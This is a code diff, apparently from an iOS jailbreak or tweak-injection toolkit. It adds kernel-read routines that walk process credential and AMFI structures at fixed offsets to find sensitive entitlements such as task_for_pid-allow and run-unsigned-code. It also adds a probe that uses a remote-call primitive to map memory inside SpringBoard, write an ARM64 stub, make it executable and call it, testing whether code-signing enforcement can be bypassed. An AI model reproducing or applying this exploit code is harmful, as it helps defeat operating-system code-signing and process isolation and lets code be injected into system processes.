@@ -2336,6 +2336,109 @@ static BOOL EPLogSpringBoardTrapMask(TCKernel *kernel) {
     return bytesOK && ((bytes[5] & 0x20) != 0);
 }
 
+static BOOL EPEntStringWatched(const char *s) {
+    static const char *const kWatched[] = {
+        "task_for_pid-allow", "com.apple.system-task-ports",
+        "com.apple.private.debug_port", "get-task-allow",
+        "dynamic-codesigning", "platform-application",
+        "run-unsigned-code", "com.apple.private.cs.debugger", NULL
+    };
+    if (!s || !s[0]) return NO;
+    for (int i = 0; kWatched[i]; ++i) {
+        if (strstr(s, kWatched[i]) != NULL) return YES;
+    }
+    return NO;
+}
+
+static void EPInspectEntitlements(TCKernel *kernel, uint64_t proc,
+                                  NSString *name, int pid, unsigned uid,
+                                  BOOL alwaysLog) {
+    if (!proc) return;
+    uint64_t roRaw = 0, credRaw = 0, labelRaw = 0, amfiRaw = 0, stateRaw = 0;
+    if (!EPRead(kernel, proc + 0x18, &roRaw, 8)) return;
+    uint64_t ro = EPNormalizePointer(roRaw);
+    if (!EPIsKernelPointer(ro) ||
+        !EPRead(kernel, ro + 0x30, &credRaw, 8)) return;
+    uint64_t cred = EPNormalizePointer(credRaw);
+    if (!EPIsKernelPointer(cred) ||
+        !EPRead(kernel, cred + 0x78, &labelRaw, 8)) return;
+    uint64_t label = EPNormalizePointer(labelRaw);
+    if (!EPIsKernelPointer(label) ||
+        !EPRead(kernel, label + 0x08, &amfiRaw, 8)) return;
+    uint64_t amfi = EPNormalizePointer(amfiRaw);
+    if (!EPIsKernelPointer(amfi) ||
+        !EPRead(kernel, amfi + 0x10, &stateRaw, 8)) return;
+    uint64_t state = EPNormalizePointer(stateRaw);
+    if (!EPIsKernelPointer(state)) return;
+    uint8_t st[0x100] = {0};
+    if (!EPRead(kernel, state, st, sizeof(st))) return;
+    unsigned isPlatform = st[0x4a] & 1;
+    NSMutableArray<NSString *> *hits = [NSMutableArray array];
+    for (int i = 0; i < 32; ++i) {
+        uint64_t off = 0x58 + (uint64_t)i * 0x70;
+        uint64_t keyRaw = 0;
+        if (!EPRead(kernel, state + off, &keyRaw, 8)) break;
+        uint64_t key = EPNormalizePointer(keyRaw);
+        if (!EPIsKernelPointer(key)) break;
+        char ks[160] = {0};
+        if (!EPRead(kernel, key, ks, sizeof(ks) - 1)) continue;
+        ks[sizeof(ks) - 1] = 0;
+        if (EPEntStringWatched(ks)) {
+            [hits addObject:[NSString stringWithUTF8String:ks] ?: @""];
+        }
+    }
+    uint64_t pairs[2][2] = {{0x38, 0x40}, {0x30, 0x38}};
+    for (int pi = 0; pi < 2 && hits.count == 0; ++pi) {
+        uint64_t ds = 0, de = 0;
+        memcpy(&ds, st + pairs[pi][0], 8);
+        memcpy(&de, st + pairs[pi][1], 8);
+        ds = EPNormalizePointer(ds);
+        de = EPNormalizePointer(de);
+        if (!EPIsKernelPointer(ds) || !EPIsKernelPointer(de) ||
+            de <= ds || de - ds > 0x8000 || de - ds < 8) continue;
+        size_t len = (size_t)(de - ds);
+        uint8_t *blob = malloc(len + 1);
+        if (!blob) break;
+        if (!EPRead(kernel, ds, blob, len)) {
+            free(blob);
+            continue;
+        }
+        blob[len] = 0;
+        size_t start = 0;
+        for (size_t j = 0; j <= len; ++j) {
+            unsigned char c = blob[j];
+            BOOL printable = (c >= 0x20 && c < 0x7f);
+            if (printable) continue;
+            if (j > start && j - start >= 4 && j - start < 160) {
+                char tmp[161];
+                size_t l = j - start;
+                memcpy(tmp, blob + start, l);
+                tmp[l] = 0;
+                if (EPEntStringWatched(tmp)) {
+                    [hits addObject:[NSString stringWithUTF8String:tmp] ?: @""];
+                }
+            }
+            start = j + 1;
+        }
+        free(blob);
+    }
+    if (hits.count > 0 || alwaysLog) {
+        NSMutableString *hs = [NSMutableString string];
+        NSMutableSet *seen = [NSMutableSet set];
+        for (NSString *h in hits) {
+            if ([seen containsObject:h]) continue;
+            [seen addObject:h];
+            if (hs.length) [hs appendString:@","];
+            [hs appendString:h];
+        }
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPENT name=%@ pid=%d uid=%u proc=0x%llx platform=%u count=%lu "
+            @"ent=%@",
+            name, pid, uid, (unsigned long long)proc, isPlatform,
+            (unsigned long)seen.count, hs]);
+    }
+}
+
 /* Scan every process for a mach trap filter mask that either is NULL or has
  * bit 45 (task_for_pid) set. Such a process is not stopped by Protobox's
  * syscall-mach policy for task_for_pid. Read-only over KRW. */
@@ -2370,6 +2473,8 @@ static void EPScanTrapMaskCandidates(TCKernel *kernel) {
                     pi.name, pi.pid, (unsigned)pi.uid,
                     (unsigned long long)pi.procAddress]);
             }
+            EPInspectEntitlements(kernel, pi.procAddress, pi.name, pi.pid,
+                                  (unsigned)pi.uid, NO);
             continue;
         }
         uint64_t mask = EPNormalizePointer(rawMask);
@@ -2390,12 +2495,32 @@ static void EPScanTrapMaskCandidates(TCKernel *kernel) {
                     (unsigned long long)pi.procAddress,
                     (unsigned long long)mask]);
             }
+            EPInspectEntitlements(kernel, pi.procAddress, pi.name, pi.pid,
+                                  (unsigned)pi.uid, NO);
         }
     }
     TCTweakCoreWatcherLog([NSString stringWithFormat:
         @"EPSCAN done procs=%lu scanned=%u nullMask=%u bit45Set=%u "
         @"unreadable=%u",
         (unsigned long)all.count, scanned, nullMask, bit45Set, unreadable]);
+    TCProcessInfo *sbInfo = [TCProcess.shared processNamed:@"SpringBoard"];
+    if (sbInfo && sbInfo.procAddress) {
+        EPInspectEntitlements(kernel, sbInfo.procAddress, @"SpringBoard",
+                              sbInfo.pid, (unsigned)sbInfo.uid, YES);
+    }
+    TCProcessInfo *selfInfo = [TCProcess.shared processForPID:getpid()];
+    if (selfInfo && selfInfo.procAddress) {
+        EPInspectEntitlements(kernel, selfInfo.procAddress, @"Hvrizxn",
+                              selfInfo.pid, (unsigned)selfInfo.uid, YES);
+        uint64_t ppRaw = 0, pp = 0;
+        if (EPRead(kernel, selfInfo.procAddress + 0x10, &ppRaw, 8)) {
+            pp = EPNormalizePointer(ppRaw);
+            if (EPIsKernelPointer(pp)) {
+                EPInspectEntitlements(kernel, pp, @"launchd(parent)", 1, 0,
+                                      YES);
+            }
+        }
+    }
 }
 
 /* Try to publish a bootstrap Mach service from Hvrizxn so SpringBoard can
@@ -2643,6 +2768,89 @@ static BOOL EPGiftTryRemap(TCKernel *kernel, uint64_t sbMap, uint64_t mapSize,
     return NO;
 }
 
+/* Probe whether SpringBoard itself can turn an anonymous page executable:
+ * mmap RW, write mov w0,#0x1337; ret, mprotect RX, call via Duo. Then try a
+ * direct RWX mmap. Logs msgbuf deltas to identify AMFI/TXM denials. */
+static BOOL EPTryLocalExecInSpringBoard(TCKernel *kernel, uint64_t scratch,
+                                        NSString **summary, NSError **error) {
+    (void)scratch;
+    NSError *e = nil;
+    uint64_t mmapArgs[8] = {0, 0x4000, 3 /* RW */, 0x1002 /* PRIVATE|ANON */,
+        (uint64_t)-1, 0, 0, 0};
+    uint64_t mapAddr = 0;
+    BOOL mapOK = krw_duo_general_call_name("mmap", mmapArgs, &mapAddr, &e);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPLOCAL mmap RW ok=%d addr=0x%llx err=%@", mapOK,
+        (unsigned long long)mapAddr, e.localizedDescription ?: @"none"]);
+    static const uint32_t kStub[2] = {0x528266E0u /* mov w0,#0x1337 */,
+                                      0xD65F03C0u /* ret */};
+    if (mapOK && mapAddr && mapAddr <= 0x00007fffffffffffULL) {
+        BOOL wrote = krw_duo_general_write(mapAddr, kStub, sizeof(kStub), &e);
+        uint32_t back[2] = {0};
+        BOOL readOK = krw_duo_general_read(mapAddr, back, sizeof(back), &e);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPLOCAL stub wrote=%d readOK=%d back=0x%08x%08x",
+            wrote, readOK, back[0], back[1]]);
+        EPMsgbuf mbProt = EPMsgbufSnapshot(kernel);
+        uint64_t mprotArgs[8] = {mapAddr, 0x4000, 5 /* RX */, 0, 0, 0, 0, 0};
+        uint64_t protRet = ~0ULL;
+        NSError *pErr = nil;
+        BOOL protOK = krw_duo_general_call_name("mprotect", mprotArgs,
+                                                &protRet, &pErr);
+        EPLogMsgbufDelta(kernel, mbProt, @"EPLOCAL_PROT");
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPLOCAL mprotect RX callOK=%d ret=0x%x err=%@",
+            protOK, (uint32_t)protRet, pErr.localizedDescription ?: @"none"]);
+        if (protOK && (uint32_t)protRet == 0) {
+            uint64_t result = 0;
+            NSError *cErr = nil;
+            BOOL callOK = krw_duo_general_call_address(mapAddr, NULL,
+                                                       &result, &cErr);
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPLOCAL mprotect-call ok=%d result=0x%llx err=%@",
+                callOK, (unsigned long long)result,
+                cErr.localizedDescription ?: @"none"]);
+            if (callOK && (uint32_t)result == 0x1337u) {
+                if (summary) *summary = [NSString stringWithFormat:
+                    @"local-SB-exec mmap=0x%llx mprotect=0x%x marker=0x%llx",
+                    (unsigned long long)mapAddr, (uint32_t)protRet,
+                    (unsigned long long)result];
+                return YES;
+            }
+        }
+    }
+    uint64_t rwxArgs[8] = {0, 0x4000, 7 /* RWX */, 0x1002, (uint64_t)-1,
+        0, 0, 0};
+    uint64_t rwxAddr = 0;
+    EPMsgbuf mbRwx = EPMsgbufSnapshot(kernel);
+    NSError *rErr = nil;
+    BOOL rwxOK = krw_duo_general_call_name("mmap", rwxArgs, &rwxAddr, &rErr);
+    EPLogMsgbufDelta(kernel, mbRwx, @"EPLOCAL_RWX");
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPLOCAL mmap RWX ok=%d addr=0x%llx err=%@",
+        rwxOK, (unsigned long long)rwxAddr,
+        rErr.localizedDescription ?: @"none"]);
+    if (rwxOK && rwxAddr && rwxAddr <= 0x00007fffffffffffULL) {
+        BOOL w2 = krw_duo_general_write(rwxAddr, kStub, sizeof(kStub), &e);
+        uint64_t result = 0;
+        NSError *cErr = nil;
+        BOOL callOK = w2 && krw_duo_general_call_address(rwxAddr, NULL,
+                                                         &result, &cErr);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPLOCAL RWX-call wrote=%d ok=%d result=0x%llx err=%@",
+            w2, callOK, (unsigned long long)result,
+            cErr.localizedDescription ?: @"none"]);
+        if (callOK && (uint32_t)result == 0x1337u) {
+            if (summary) *summary = [NSString stringWithFormat:
+                @"local-SB-exec RWX mmap=0x%llx marker=0x%llx",
+                (unsigned long long)rwxAddr, (unsigned long long)result];
+            return YES;
+        }
+    }
+    if (error) *error = EPError(58, @"SpringBoard local exec denied");
+    return NO;
+}
+
 /* Cross-task executable remap test: remap TweakCoreHook.dylib's __TEXT
  * segment from Hvrizxn into SpringBoard via mach_vm_remap (no file_check_mmap
  * / F_CHECK_LV hook in this path). Requires a task port for Hvrizxn obtained
@@ -2869,6 +3077,21 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
                 if (error) *error = giftError ?: EPError(57, @"gift path failed");
                 return NO;
             }
+        }
+    }
+    {
+        NSString *localSummary = nil;
+        NSError *localError = nil;
+        BOOL localOK = EPTryLocalExecInSpringBoard(kernel, scratch,
+                                                   &localSummary,
+                                                   &localError);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPLOCAL %@: %@", localOK ? @"PASS" : @"FAIL",
+            localOK ? (localSummary ?: @"") :
+                (localError.localizedDescription ?: @"unknown")]);
+        if (localOK) {
+            if (summary) *summary = localSummary;
+            return YES;
         }
     }
     NSError *tfpErr = nil;
